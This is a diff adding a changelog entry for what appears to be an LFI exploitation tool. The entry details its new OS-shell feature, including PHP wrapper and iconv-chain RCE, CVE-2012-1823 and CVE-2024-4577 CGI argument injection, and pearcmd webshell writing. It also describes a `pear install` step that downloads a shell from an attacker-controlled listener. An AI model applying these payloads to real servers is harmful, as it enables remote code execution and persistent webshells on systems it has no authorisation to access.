@@ -1,3 +1,40 @@
+### 2026/12/08 - v3.0#beta.05
+
+#### New Features
+* Added `--os-shell` parameter for interactive OS command execution. When specified, BTteaLFI attempts RCE through all detected techniques in priority order and provides an `os-shell>` prompt on success. Supported RCE techniques:
+
+  1. **expect://** — direct command execution via the expect wrapper.
+
+  2. **php://input (code exec)** — sends PHP code in the POST body with `hex2bin()` for safe command encoding. Only works for GET injection points (POST body is used for the PHP code).
+
+  3. **CVE-2012-1823 / CVE-2024-4577 (PHP CGI)** — constructs `data://` URIs with `hex2bin()` for each command. The CGI techniques bypass normal injection points and construct their own exploit URLs.
+
+  4. **data:// wrapper** — inline PHP code with base64 encoding. URL-encodes `+`, `/`, `=` in base64 to avoid parameter parsing issues.
+
+  5. **pearcmd (config-create)** — writes a persistent webshell that reads commands from the `X-C` HTTP header via `$_SERVER['HTTP_X_C']`. The webshell is written once during setup; subsequent commands are fast single-request operations.
+
+  6. **php://filter (executable)** — uses iconv chain to prepend PHP code that reads commands from the `X-C` header via backtick operator. The PHP template `<?php echo"PREFIX".`$_SERVER[HTTP_X_C]`."SUFFIX";   //` (54 bytes) is carefully designed: length divisible by 3 (no base64 `=` padding), `//` replaces `?>` (whose `>` = 0x3E always produces base64 `+`), and all-letter markers keep base64 indices below 62. The iconv chain is built once and reused for every command.
+
+  7. **php://filter (read-only) → CVE-2024-2961** — when php://filter is detected as read-only (prepended PHP code appears as literal text instead of executing), attempts CVE-2024-2961 exploitation. Probes for `ISO-2022-CN-EXT` charset availability via `convert.iconv.UTF-8.ISO-2022-CN-EXT`, then attempts to trigger the glibc iconv heap buffer overflow. Full heap exploitation (write primitive via corrupted `zend_mm_heap`) requires version-specific offsets; detection and charset probing are implemented.
+
+  The os-shell logic includes automatic detection of whether php://filter is executable or read-only: it prepends `<?php echo "MARKER";; //` via iconv chain and checks if the marker appears in the response body without literal `<?php` tags.
+
+* Added pearcmd.php exploitation technique (`PEAR`): detects `pearcmd.php` at known paths (`/usr/local/lib/php/pearcmd.php`, `/usr/share/pear/pearcmd.php`), verifies it is executable (not just readable), then exploits PHP's `register_argc_argv` via query string argv splitting (`+`). Two exploitation methods are attempted in order:
+
+  1. **config-create** (no outbound connection needed): `pear config-create /<?php%0Aecho"marker";?> /tmp/shell.php` writes a PEAR config file with PHP code embedded in the serialized root-path value. Uses `%0A` (URL-encoded newline) as the required whitespace after `<?php` — PHP URL-decodes argv elements, so `%0A` becomes `\n` which is valid whitespace. The tool tries multiple writable directories (`/tmp`, `/dev/shm`, `/var/tmp`) and verifies success by including the written file via LFI.
+
+  2. **install** (requires outbound connection from target): `pear install -R /tmp <url>` downloads a PHP shell from the attacker's local listener (same `--callback-host`/`--callback-port` as RFI/SSRF) and writes it under `/tmp/tmp/pear/download/<filename>`, which is then included via LFI.
+
+  Supports both GET and POST injection points (POST uses query string for argv while keeping the pearcmd path in the POST body).
+
+* Added PHP CGI argument injection technique (`CGI`):
+
+  1. **CVE-2012-1823**: detects PHP CGI by sending `?-s` and checking for PHP source display (syntax-highlighted code). If CGI is confirmed, attempts RCE via `-d allow_url_include=1 -d auto_prepend_file=data://text/plain;base64,...` with a randomized PHP marker. The base64 payload uses `<?php echo "MARKER";; //` (24 bytes): double semicolons (`;;`) plus a line comment (`//`) instead of `?>` — the closing tag's `>` (0x3E) always maps to base64 index 62 (`+`), while `//` (0x2F 0x2F) stays safe. 24 bytes is divisible by 3, eliminating `=` padding. All-letter markers (A-Za-z) produce 6-bit indices below 62, so the full base64 output is purely alphanumeric — no `+` (splits PHP argv), `/`, or `=` (makes PHP CGI treat query as GET parameters). All `=` between parameter names and values are encoded as `%3d`.
+
+  2. **CVE-2024-4577** (Windows): checks for `php-cgi.exe` at known paths (`/php-cgi/php-cgi.exe`, `/cgi-bin/php-cgi.exe`, `/php-cgi.exe`) — a 500 response indicates CGI processing. Then exploits the soft hyphen bypass (`%AD` instead of `-`) which Windows Best-Fit character mapping converts to `-`, bypassing the CVE-2012-1823 fix. Uses the same `data://` base64 marker payload.
+
+---
+
 ### 2026/12/08 - v3.0#beta.04
 
 #### New Features
